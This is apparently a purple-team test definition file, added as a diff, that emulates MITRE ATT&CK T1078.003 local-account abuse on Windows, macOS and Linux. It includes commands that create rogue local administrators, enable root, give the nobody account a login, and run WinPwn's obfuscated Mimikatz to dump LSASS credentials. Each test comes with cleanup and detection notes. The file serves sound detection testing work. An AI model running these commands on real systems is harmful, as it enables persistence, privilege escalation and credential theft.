@@ -1,0 +1,634 @@
+attack_technique: T1078.003
+display_name: 'Valid Accounts: Local Accounts'
+tactics:
+  - initial-access
+  - persistence
+  - privilege-escalation
+  - stealth
+description: |
+  Adversaries use local accounts, ones they create, revive or steal, to keep access and to escalate. That includes new local administrators, dormant or locked accounts brought back to life, system accounts such as nobody given a shell, the macOS root account switched on, and credentials taken from memory and reused.
+
+  Every account a test creates has a random password generated during the test and is deleted in cleanup; existing accounts that a test changes are saved first and put back exactly.
+defenses:
+  - Alerting on new local accounts and changes to local administrator groups (Windows 4720 and 4732; auditd on useradd
+    and usermod; macOS Endpoint Security).
+  - Randomising and rotating local administrator passwords (Windows LAPS) so stolen local credentials do not work
+    elsewhere.
+  - Keeping service accounts without shells or passwords and checking them regularly.
+tests:
+  - id: 52d06ffb-8fcc-4606-b81a-67c40abf12cf
+    name: Local administrator account created with net user
+    description: Creates a local account with net user /add and adds it to the Administrators group with net localgroup,
+      a common way to keep access.
+    source:
+      type: art
+      art_guid: a524ce99-86de-4db6-b4f9-e08f35a47a15
+      art_name: Create local account with admin privileges
+      changes: The account name is an input and the password is random, generated during the test and never stored
+        (ART uses a fixed password from its inputs); skipped if the account already exists, so cleanup never deletes
+        a real account; success checks the account is in Administrators; cleanup removes it from the group, deletes
+        it and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account to create and delete.
+        type: string
+        default: simtest-art-test
+    dependencies:
+      - check: if (Get-LocalUser -Name "#{user_name}" -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: 'No local account named #{user_name} exists yet'
+    execute:
+      shell: powershell
+      command: |
+        $u = "#{user_name}"
+        $pw = "Sim" + (-join ((48..57) + (65..90) + (97..122) | Get-Random -Count 16 | ForEach-Object { [char]$_ })) + "!"
+        net user $u /add | Out-Null
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        net user $u $pw | Out-Null
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        net localgroup administrators $u /add
+        if ($LASTEXITCODE -ne 0) { exit 1 }
+        if (-not (Get-LocalGroupMember -SID S-1-5-32-544 | Where-Object { $_.Name -like "*\$u" })) { exit 1 }
+        exit 0
+    success_criteria: The new account exists and is a member of Administrators.
+    cleanup:
+      shell: powershell
+      command: |
+        net localgroup administrators "#{user_name}" /delete 2>$null | Out-Null
+        net user "#{user_name}" /delete 2>$null | Out-Null
+      verify: if (Get-LocalUser -Name "#{user_name}" -ErrorAction SilentlyContinue) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Security 4720 (account created), 4732 (added to Administrators), 4722 (enabled) and 4724 (password reset);
+        net user /add and net localgroup administrators /add in process telemetry; logons by new or rarely used local
+        accounts (4624).
+      false_positives: Administrators creating and maintaining accounts; check against change tickets and the account
+        doing it.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: 752ec6b6-dfe9-4f2e-ba70-55533b993e43
+    name: Local administrator account created with dscl (macOS)
+    description: Creates a local account record by record with dscl, sets its password and adds it to the admin group.
+    source:
+      type: art
+      art_guid: f1275566-1c26-4b66-83e3-7f9f7f964daa
+      art_name: Create local account with admin privileges - MacOS
+      changes: The UniqueID is the next free one above the highest in use (ART hard-codes 503, which may belong to
+        someone else) and the primary group is staff (20) (ART uses 503, which is not a group); the password is random,
+        generated during the test and never stored (ART uses mySecretPassword); skipped if the account already exists;
+        success checks admin membership; cleanup deletes the account and is verified.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account to create and delete.
+        type: string
+        default: simtestuser
+    dependencies:
+      - check: '! dscl . -read /Users/#{user_name} >/dev/null 2>&1'
+        shell: sh
+        description: 'No account named #{user_name} exists yet'
+    execute:
+      shell: sh
+      command: |
+        U=#{user_name}
+        uid=$(( $(dscl . -list /Users UniqueID | awk '{print $2}' | sort -n | tail -1) + 1 ))
+        [ "$uid" -lt 600 ] && uid=600
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        dscl . -create /Users/$U || exit 1
+        dscl . -create /Users/$U UserShell /bin/bash
+        dscl . -create /Users/$U RealName "SimTest User"
+        dscl . -create /Users/$U UniqueID $uid
+        dscl . -create /Users/$U PrimaryGroupID 20
+        dscl . -create /Users/$U NFSHomeDirectory /var/empty
+        dscl . -passwd /Users/$U "$PW" || exit 1
+        dscl . -append /Groups/admin GroupMembership $U || exit 1
+        dseditgroup -o checkmember -m $U admin || exit 1
+    success_criteria: The account exists and is a member of admin.
+    cleanup:
+      shell: sh
+      command: |-
+        case "#{user_name}" in ""|*/*|.*) exit 0;; esac
+        dseditgroup -o edit -d #{user_name} -t user admin >/dev/null 2>&1
+        dscl . -delete /Users/#{user_name} >/dev/null 2>&1
+        rm -rf /Users/#{user_name}
+        true
+      verify: '! dscl . -read /Users/#{user_name} >/dev/null 2>&1 && ! dseditgroup -o checkmember -m #{user_name}
+        admin >/dev/null 2>&1 && [ ! -e /Users/#{user_name} ]'
+    analyst_notes:
+      triage: dscl, sysadminctl, dseditgroup and dsenableroot in process telemetry; Endpoint Security and unified
+        log (opendirectoryd) events for new users, admin group changes and the root account being enabled.
+      false_positives: Administrators creating and maintaining accounts; check against change tickets and the account
+        doing it.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: 5a65e8b0-5d74-4f26-a7c0-41789a7dde84
+    name: Local administrator account created with sysadminctl (macOS)
+    description: Creates a local administrator account in one step with sysadminctl -addUser -admin.
+    source:
+      type: art
+      art_guid: 191db57d-091a-47d5-99f3-97fde53de505
+      art_name: Create local account with admin privileges using sysadminctl utility - MacOS
+      changes: Runs as root without the interactive flag, so no authentication dialog has to be answered (ART's 'interactive'
+        mode waits for one); the password is random, generated during the test and never stored (ART uses !pass123!);
+        skipped if the account already exists; success checks admin membership; cleanup deletes the account and its
+        home folder and is verified.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account to create and delete.
+        type: string
+        default: simtest-tester
+    dependencies:
+      - check: '! dscl . -read /Users/#{user_name} >/dev/null 2>&1'
+        shell: sh
+        description: 'No account named #{user_name} exists yet'
+    execute:
+      shell: sh
+      command: |
+        U=#{user_name}
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        sysadminctl -addUser $U -fullName "SimTest User" -password "$PW" -admin || exit 1
+        dseditgroup -o checkmember -m $U admin || exit 1
+    success_criteria: The account exists and is a member of admin.
+    cleanup:
+      shell: sh
+      command: |-
+        case "#{user_name}" in ""|*/*|.*) exit 0;; esac
+        sysadminctl -deleteUser #{user_name} >/dev/null 2>&1; rm -rf /Users/#{user_name}; true
+      verify: '! dscl . -read /Users/#{user_name} >/dev/null 2>&1 && [ ! -e /Users/#{user_name} ]'
+    analyst_notes:
+      triage: dscl, sysadminctl, dseditgroup and dsenableroot in process telemetry; Endpoint Security and unified
+        log (opendirectoryd) events for new users, admin group changes and the root account being enabled.
+      false_positives: Administrators creating and maintaining accounts; check against change tickets and the account
+        doing it.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: c441c0d5-655e-4e86-866f-d18d280996cd
+    name: Root account enabled with dsenableroot (macOS, guided)
+    description: Enables the normally disabled macOS root account with dsenableroot and gives it a password, then
+      disables it again.
+    source:
+      type: art
+      art_guid: 20b40ea9-0e17-4155-b8e6-244911a678ac
+      art_name: Enable root account using dsenableroot utility - MacOS
+      changes: 'Converted to a guided test: dsenableroot asks for an administrator''s password and the new root password
+        interactively, which ART''s automated run cannot answer (ART''s second command also uses art-tester, an account
+        it never creates); the steps check root was enabled and that it is disabled again.'
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: manual
+      command: |-
+        1. Check root is disabled now: dscl . -read /Users/root Password   (shows Password: * when disabled)
+        2. Run: dsenableroot
+           Enter your own administrator password, then a throwaway root password twice.
+        3. Check root is enabled: dscl . -read /Users/root AuthenticationAuthority   (now lists a ShadowHash)
+        Press Enter once root is enabled, b if something blocked it, or s to skip.
+    success_criteria: dsenableroot reports that root was enabled.
+    cleanup:
+      shell: manual
+      command: |-
+        Run: dsenableroot -d   (enter your administrator password)
+        Then check: dscl . -read /Users/root Password   shows Password: *
+      verify: 'dscl . -read /Users/root Password   must show Password: *'
+    analyst_notes:
+      triage: dscl, sysadminctl, dseditgroup and dsenableroot in process telemetry; Endpoint Security and unified
+        log (opendirectoryd) events for new users, admin group changes and the root account being enabled. The root
+        account becoming enabled is rare and worth an alert on its own.
+      false_positives: Almost none; Apple discourages enabling root.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: 29ecf96e-7fcc-4486-ad50-d3bc27fdb38a
+    name: Account added to the admin group with dseditgroup (macOS)
+    description: Creates a standard test account and then makes it an administrator with dseditgroup, as attackers
+      do with an account they already control.
+    source:
+      type: art
+      art_guid: 433842ba-e796-4fd5-a14f-95d3a1970875
+      art_name: Add a new/existing user to the admin group using dseditgroup utility - macOS
+      changes: Creates the standard account first (ART adds art-user, which it never creates, so its command fails);
+        the password is random, generated during the test and never stored; skipped if the account already exists;
+        success checks admin membership; cleanup deletes the account and is verified.
+    platforms:
+      - macos
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account to create, promote and delete.
+        type: string
+        default: simtest-user
+    dependencies:
+      - check: '! dscl . -read /Users/#{user_name} >/dev/null 2>&1'
+        shell: sh
+        description: 'No account named #{user_name} exists yet'
+    execute:
+      shell: sh
+      command: |
+        U=#{user_name}
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        sysadminctl -addUser $U -fullName "SimTest User" -password "$PW" || exit 1
+        dseditgroup -o checkmember -m $U admin >/dev/null 2>&1 && { echo "$U is already an administrator" >&2; exit 1; }
+        dseditgroup -o edit -a $U -t user admin || exit 1
+        dseditgroup -o checkmember -m $U admin || exit 1
+    success_criteria: The account is a member of admin.
+    cleanup:
+      shell: sh
+      command: |-
+        case "#{user_name}" in ""|*/*|.*) exit 0;; esac
+        dseditgroup -o edit -d #{user_name} -t user admin >/dev/null 2>&1; sysadminctl -deleteUser #{user_name} >/dev/null 2>&1; rm -rf /Users/#{user_name}; true
+      verify: '! dscl . -read /Users/#{user_name} >/dev/null 2>&1 && [ ! -e /Users/#{user_name} ]'
+    analyst_notes:
+      triage: dscl, sysadminctl, dseditgroup and dsenableroot in process telemetry; Endpoint Security and unified
+        log (opendirectoryd) events for new users, admin group changes and the root account being enabled.
+      false_positives: Administrators creating and maintaining accounts; check against change tickets and the account
+        doing it.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: 9dc29b6d-4a15-4244-be8b-b6833624adb5
+    name: Local credentials dumped with WinPwn's obfuscated Mimikatz (obfuskittiedump)
+    description: Loads WinPwn and runs obfuskittiedump, an obfuscated PowerShell Mimikatz that reads credentials from
+      LSASS so they can be reused as valid local accounts. WinPwn downloads further scripts from GitHub while it runs.
+      Output is not stored in reports.
+    source:
+      type: art
+      art_guid: 9e9fd066-453d-442f-88c1-ad7911d32912
+      art_name: WinPwn - Loot local Credentials - powerhell kittie
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder,
+        which cleanup removes and verifies; output is never stored; skipped when GitHub is unreachable; success checks
+        the function loaded and finished.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-obfuskittiedump" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-obfuskittiedump"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command obfuskittiedump -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { obfuskittiedump -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and obfuskittiedump finishes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-obfuskittiedump" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-obfuskittiedump") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: LSASS access by PowerShell (Sysmon 10 with GrantedAccess 0x1010 or 0x1fffff), AMSI and script block
+        logging (4104) for WinPwn and the Mimikatz builds it loads.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: e1c67953-7bf0-4a70-b8f6-c1767ef196d9
+    name: Local credentials dumped with WinPwn's SafetyKatz (safedump)
+    description: Loads WinPwn and runs safedump, which uses SafetyKatz to dump LSASS and read credentials from the
+      dump. WinPwn downloads further scripts from GitHub while it runs. Output is not stored in reports.
+    source:
+      type: art
+      art_guid: e9fdb899-a980-4ba4-934b-486ad22e22f4
+      art_name: WinPwn - Loot local Credentials - Safetykatz
+      changes: WinPwn.ps1 comes from the hash-pinned manifest (ART downloads it at run time); runs in its own folder,
+        which cleanup removes and verifies; output is never stored; skipped when GitHub is unreachable; success checks
+        the function loaded and finished.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+      - check: try { Invoke-WebRequest -Uri "https://raw.githubusercontent.com" -Method Head -UseBasicParsing -TimeoutSec
+          15 | Out-Null; exit 0 } catch { if ($_.Exception.Response) { exit 0 } else { exit 1 } }
+        shell: powershell
+        description: GitHub (raw.githubusercontent.com) is reachable for WinPwn's own downloads
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-winpwn-safedump" | Out-Null
+        Set-Location "$env:TEMP\simtest-winpwn-safedump"
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        if (-not (Get-Command safedump -ErrorAction SilentlyContinue)) { Write-Error "WinPwn did not load (blocked?)"; exit 1 }
+        try { safedump -consoleoutput -noninteractive } catch { Write-Error $_; exit 1 }
+      timeout_seconds: 900
+    success_criteria: WinPwn loads and safedump finishes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-winpwn-safedump" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-winpwn-safedump") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: LSASS access by PowerShell (Sysmon 10 with GrantedAccess 0x1010 or 0x1fffff), AMSI and script block
+        logging (4104) for WinPwn and the Mimikatz builds it loads.
+      false_positives: Authorised penetration tests.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: e79088af-0a5e-47c3-b263-c015cb5fef47
+    name: Local account created with useradd and used with su (Linux)
+    description: Creates a local account with a password hash on the command line (useradd --password) and runs a
+      command as it with su.
+    source:
+      type: art
+      art_guid: 02a91c34-8a5b-4bed-87af-501103eb5357
+      art_name: Create local account (Linux)
+      changes: the password is random, generated during the test and never stored, and hashed with SHA-512 where openssl
+        supports it (ART sets the password art with MD5-crypt); the FreeBSD branch is left out (it sets the password
+        of testuser1 instead of the new account); skipped if the account already exists; success checks su ran as
+        the new account; cleanup deletes the account and its home folder and is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account to create and delete.
+        type: string
+        default: simtest-art
+    dependencies:
+      - check: '! id #{user_name} >/dev/null 2>&1'
+        shell: sh
+        description: 'No account named #{user_name} exists yet'
+    execute:
+      shell: sh
+      command: |
+        U=#{user_name}
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        H=$(openssl passwd -6 "$PW" 2>/dev/null) || H=$(openssl passwd -1 "$PW") || exit 1
+        useradd --shell /bin/bash --create-home --password "$H" $U || exit 1
+        out=$(su $U -c "whoami; exit") || exit 1
+        echo "$out"
+        [ "$out" = "$U" ] || exit 1
+    success_criteria: su runs whoami as the new account.
+    cleanup:
+      shell: sh
+      command: 'userdel -r #{user_name} >/dev/null 2>&1; true'
+      verify: '! id #{user_name} >/dev/null 2>&1'
+    analyst_notes:
+      triage: 'useradd, usermod, chsh and su in process telemetry and auth logs (/var/log/auth.log, /var/log/secure,
+        journal): new accounts, unlocked or re-dated accounts, and system accounts such as nobody given a shell or
+        password.'
+      false_positives: Administrators creating and maintaining accounts; check against change tickets and the account
+        doing it.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: 19cc39ad-aa0d-41ca-b51f-1fda81276ce1
+    name: Locked and expired account reactivated (Linux)
+    description: Creates an account, locks and expires it, then unlocks it and pushes its expiry date out, as attackers
+      do to revive dormant accounts, and runs a command as it.
+    source:
+      type: art
+      art_guid: d2b95631-62d7-45a3-aaef-0972cea97931
+      art_name: Reactivate a locked/expired account (Linux)
+      changes: the password is random, generated during the test and never stored; skipped if the account already
+        exists; success checks the account is unlocked, no longer expired and usable; cleanup deletes the account
+        and is verified.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      user_name:
+        description: Account to create and delete.
+        type: string
+        default: simtest-art
+    dependencies:
+      - check: '! id #{user_name} >/dev/null 2>&1'
+        shell: sh
+        description: 'No account named #{user_name} exists yet'
+    execute:
+      shell: sh
+      command: |
+        U=#{user_name}
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        H=$(openssl passwd -6 "$PW" 2>/dev/null) || H=$(openssl passwd -1 "$PW") || exit 1
+        useradd --shell /bin/bash --create-home --password "$H" $U || exit 1
+        usermod --lock $U && usermod --expiredate 1 $U || exit 1
+        usermod --unlock $U && usermod --expiredate 99999 $U || exit 1
+        passwd -S $U 2>/dev/null | awk '{print $2}' | grep -q "^L" && exit 1
+        out=$(su -c whoami $U) || exit 1
+        echo "$out"
+        [ "$out" = "$U" ] || exit 1
+    success_criteria: The account is unlocked, its expiry is in the future and su runs as it.
+    cleanup:
+      shell: sh
+      command: 'userdel -r #{user_name} >/dev/null 2>&1; true'
+      verify: '! id #{user_name} >/dev/null 2>&1'
+    analyst_notes:
+      triage: 'useradd, usermod, chsh and su in process telemetry and auth logs (/var/log/auth.log, /var/log/secure,
+        journal): new accounts, unlocked or re-dated accounts, and system accounts such as nobody given a shell or
+        password. usermod --unlock and --expiredate on dormant accounts.'
+      false_positives: Administrators creating and maintaining accounts; check against change tickets and the account
+        doing it.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: f9960108-7415-4d25-a85d-77216a8c9de7
+    name: Shell and password given to the nobody account (Linux)
+    description: Gives the system account nobody a login shell and a password, then runs a command as it, so a service
+      account becomes a usable login.
+    source:
+      type: art
+      art_guid: 3d2cd093-ee05-41bd-a802-59ee5c301b85
+      art_name: Login as nobody (Linux)
+      changes: The nobody account's passwd and shadow entries are saved first and put back exactly in cleanup, which
+        is verified (ART resets the shell to /usr/sbin/nologin, which may not be what it was, and leaves the password
+        set); the password is random, generated during the test and never stored (ART uses nobody); success checks
+        su ran as nobody.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: getent passwd nobody >/dev/null && command -v chsh >/dev/null 2>&1
+        shell: sh
+        description: The nobody account and chsh exist
+    execute:
+      shell: sh
+      command: |
+        B=/var/tmp/simtest-nobody
+        rm -rf "$B"; mkdir -m 700 "$B" || exit 1
+        getent passwd nobody > "$B/passwd" && getent shadow nobody > "$B/shadow" || exit 1
+        cat "$B/passwd"
+        chsh --shell /bin/bash nobody || exit 1
+        PW="Sim$(head -c 18 /dev/urandom | od -An -tx1 | tr -d " \n")!"
+        H=$(openssl passwd -6 "$PW" 2>/dev/null) || H=$(openssl passwd -1 "$PW") || exit 1
+        usermod --password "$H" nobody || exit 1
+        out=$(su -c whoami nobody) || exit 1
+        echo "$out"
+        [ "$out" = nobody ] || exit 1
+    success_criteria: su runs whoami as nobody.
+    cleanup:
+      shell: sh
+      command: |
+        B=/var/tmp/simtest-nobody
+        [ -f "$B/passwd" ] || exit 0
+        chsh --shell "$(cut -d: -f7 "$B/passwd")" nobody
+        usermod --password "$(cut -d: -f2 "$B/shadow")" nobody
+      verify: |
+        B=/var/tmp/simtest-nobody
+        [ -f "$B/passwd" ] || exit 0
+        [ "$(getent passwd nobody)" = "$(cat "$B/passwd")" ] || exit 1
+        [ "$(getent shadow nobody)" = "$(cat "$B/shadow")" ] || exit 1
+        rm -rf "$B"
+    analyst_notes:
+      triage: 'useradd, usermod, chsh and su in process telemetry and auth logs (/var/log/auth.log, /var/log/secure,
+        journal): new accounts, unlocked or re-dated accounts, and system accounts such as nobody given a shell or
+        password. A shell or password on nobody, daemon or other service accounts.'
+      false_positives: None expected; service accounts should never have a shell.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
+
+  - id: c27c567f-e537-475c-91e0-0cf78feef2f2
+    name: Command run as SYSTEM with PsExec -s
+    description: Uses PsExec -s to run a command as the built-in SYSTEM account, which PsExec does by installing and
+      starting its PSEXESVC service.
+    source:
+      type: art
+      art_guid: 6904235f-0f55-4039-8aed-41c300ff7733
+      art_name: Use PsExec to elevate to NT Authority\SYSTEM account
+      changes: PsExec comes from the hash-pinned manifest (ART downloads it at run time); the PsExec EULA setting
+        it writes is saved and restored by the runner; success checks whoami answered nt authority\system; cleanup
+        checks the PSEXESVC service is gone.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: psexec
+    registry:
+      - key: HKCU\Software\Sysinternals\PsExec
+        value: EulaAccepted
+    execute:
+      shell: cmd
+      command: |
+        rem PsExec records its EULA in HKCU\Software\Sysinternals\PsExec (value EulaAccepted)
+        "#{tool:psexec}" -accepteula -s %COMSPEC% /c whoami > "%TEMP%\simtest-psexec-whoami.txt" 2>nul
+        type "%TEMP%\simtest-psexec-whoami.txt"
+        findstr /i /c:"nt authority\system" "%TEMP%\simtest-psexec-whoami.txt" >nul || exit /b 1
+        exit /b 0
+    success_criteria: whoami run through PsExec prints nt authority\system.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-psexec-whoami.txt" -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Get-Service PSEXESVC -ErrorAction SilentlyContinue) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-psexec-whoami.txt") { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: System 7045 and Security 4697 for the PSEXESVC service; PSEXESVC.exe in C:\Windows; \\.\pipe\PSEXESVC
+        named pipes; child processes of PSEXESVC.exe.
+      false_positives: Administrators use PsExec; look for it outside admin hosts or with renamed binaries.
+    references:
+      - https://attack.mitre.org/techniques/T1078/003/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1078.003/T1078.003.yaml
